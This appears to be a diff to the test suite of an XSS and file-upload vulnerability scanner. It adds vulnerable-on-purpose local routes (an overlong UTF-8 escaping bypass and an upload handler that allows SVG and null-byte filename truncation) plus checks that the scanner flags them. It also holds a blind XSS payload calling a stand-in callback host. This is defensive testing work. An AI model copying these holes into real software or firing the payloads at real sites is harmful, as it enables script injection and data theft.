@@ -13,6 +13,7 @@ import { writeReports } from '../src/modules/report.js';
 let storedComment = '';
 let storedComment2 = '';
 let sessComment = '';
+const uploaded = new Map();
 const server = http.createServer((req, res) => {
   const u = new URL(req.url, 'http://localhost');
   res.setHeader('content-type', 'text/html');
@@ -239,6 +240,55 @@ document.getElementById('y').innerHTML = \`<code>\${stored}</code>\`;
     res.end(`<html><body><h1>Panel</h1>${secret ? `<p>Secret area: ${secret}</p>` : ''}</body></html>`);
     return;
   }
+  if (u.pathname === '/overlong') {
+    const m = req.url.match(/[?&]name=([^&]*)/);
+    let val = m ? m[1] : '';
+    val = val.replace(/%C0%BC/gi, '\u0001').replace(/%C0%BE/gi, '\u0002')
+      .replace(/%C0%BB/gi, '\u0003').replace(/%C0%BD/gi, '\u0004')
+      .replace(/%C0%A8/gi, '\u0005').replace(/%C0%A9/gi, '\u0006').replace(/%C0%A0/gi, '\u0007');
+    try { val = decodeURIComponent(val); } catch {}
+    val = val.replace(/</g, '&lt;').replace(/>/g, '&gt;');
+    val = val.replace(/\u0001/g, '<').replace(/\u0002/g, '>').replace(/\u0003/g, '{').replace(/\u0004/g, '}')
+      .replace(/\u0005/g, '(').replace(/\u0006/g, ')').replace(/\u0007/g, '`');
+    res.end(`<html><body><p>Hello ${val}</p></body></html>`);
+    return;
+  }
+  if (u.pathname === '/upload-form') {
+    res.end(`<html><body><form action="/upload-target" method="post" enctype="multipart/form-data"><input type="file" name="file"><input type="submit"></form></body></html>`);
+    return;
+  }
+  if (u.pathname === '/upload-target') {
+    if (req.method !== 'POST') { res.statusCode = 405; res.end('method not allowed'); return; }
+    const chunks = [];
+    req.on('data', (c) => chunks.push(c));
+    req.on('end', () => {
+      const body = Buffer.concat(chunks);
+      const head = body.subarray(0, 2000).toString('latin1');
+      const fn = head.match(/filename="([^"]*)"/);
+      const filename = fn ? fn[1] : 'x';
+      const ext = filename.split('.').pop().toLowerCase();
+      if (ext === 'html' || ext === 'txt') {
+        res.end('<html><body><p>File not allowed</p></body></html>');
+        return;
+      }
+      const saved = filename.includes('\0') ? filename.split('\0')[0] : filename;
+      const start = body.indexOf('\r\n\r\n');
+      const end = body.lastIndexOf('\r\n--');
+      uploaded.set(saved, body.subarray(start + 4, end));
+      res.end(`<html><body><p>File uploaded: <a href="/upload/${encodeURIComponent(saved)}">${saved}</a></p></body></html>`);
+    });
+    return;
+  }
+  if (u.pathname.startsWith('/upload/')) {
+    const name = decodeURIComponent(u.pathname.slice('/upload/'.length));
+    const content = uploaded.get(name);
+    if (!content) { res.statusCode = 404; res.end('not found'); return; }
+    const ext = name.split('.').pop().toLowerCase();
+    const types = { svg: 'image/svg+xml', html: 'text/html', js: 'text/javascript', png: 'image/png', txt: 'text/plain', jpg: 'image/jpeg' };
+    res.setHeader('content-type', types[ext] || 'application/octet-stream');
+    res.end(content);
+    return;
+  }
   res.statusCode = 404;
   res.end('<html><body>not found</body></html>');
 });
@@ -432,10 +482,29 @@ try {
   assert.ok(nameFindings.some((f) => f.sink === '$parse' && f.source === 'paramName:search'), 'param name flowing into $parse should be flagged');
   console.log('PASS dom: param-name to $parse taint detection');
 
-  const { setExtraPayloads, payloadsFor } = await import('../src/core/generator.js');
+  const { setExtraPayloads, payloadsFor, overlongEncode } = await import('../src/core/generator.js');
   setExtraPayloads('html', [`<script>fetch('https://callback.example/x')</script>`]);
   assert.ok(payloadsFor('html').some((p) => p.includes('callback.example')), 'extra blind payloads included');
   console.log('PASS generator: extra blind payloads');
+
+  assert.equal(overlongEncode('<script>alert(1)</script>'), '%C0%BCscript%C0%BEalert%C0%A81%C0%A9%C0%BC%2Fscript%C0%BE');
+  console.log('PASS generator: overlong UTF-8 encoder');
+
+  const overlongResult = await scanParam(`${base}/overlong`, 'name');
+  assert.ok(overlongResult && overlongResult.vulnerable, 'overlong UTF-8 bypass should be detected');
+  assert.ok(overlongResult.candidates.some((c) => c.overlong), 'overlong candidate should be present');
+  console.log('PASS scanner: overlong UTF-8 bypass detection');
+
+  const { findFileForms, auditUploads } = await import('../src/modules/upload.js');
+  const upDiscovered = await discoverParams(`${base}/upload-form`);
+  const upForms = findFileForms(upDiscovered.baseline.body, `${base}/upload-form`);
+  assert.equal(upForms.length, 1, 'file upload form should be found');
+  const audit = await auditUploads(upForms[0]);
+  assert.ok(audit.accepted.some((a) => a.filename === 'xkm.svg'), 'SVG upload should be accepted');
+  assert.ok(!audit.accepted.some((a) => a.filename === 'xkm.html'), 'HTML upload should be blocked');
+  assert.ok(audit.executable.some((e) => e.filename === 'xkm.svg' && e.contentType.includes('svg')), 'SVG served as image/svg+xml should be flagged executable');
+  assert.ok(audit.executable.some((e) => e.filename.includes('\0') && e.contentType.includes('html')), 'null-byte filename bypass should be flagged executable');
+  console.log('PASS uploads: audit detects executable SVG and null-byte uploads');
 
   console.log('\nAll tests passed.');
 } finally {
